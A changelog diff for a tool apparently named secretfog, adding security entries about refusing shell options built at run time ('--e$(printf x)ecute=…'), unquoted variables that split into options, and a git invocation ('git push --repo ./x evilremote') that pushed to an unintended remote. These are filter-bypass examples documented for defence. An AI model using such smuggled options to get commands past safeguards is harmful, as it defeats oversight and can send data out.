@@ -4,6 +4,13 @@ All notable changes to this project are documented here. The format follows
 [Keep a Changelog](https://keepachangelog.com/en/1.1.0/) and the project uses
 [Semantic Versioning](https://semver.org/).
 
+## [Unreleased]
+
+### Security
+
+- An option whose name is built at run time (`"--e$(printf x)ecute=…"`, `"-$(printf t)"`) or an unquoted variable or substitution that may split into options (`$OPTS`, `cp -b$X`) is refused in the readers of every tool secretfog knows, the database clients and the file-writing commands included. A quoted variable as an option's value (`-d "$BODY"`, `-d"$BODY"`) is still fine.
+- git refuses an option it does not know when any word follows it, not only an address: `git push --repo ./x evilremote` read `./x` as a local path while git pushed to `evilremote`.
+
 ## [1.1.1] - 2026-12-05
 
 ### Security
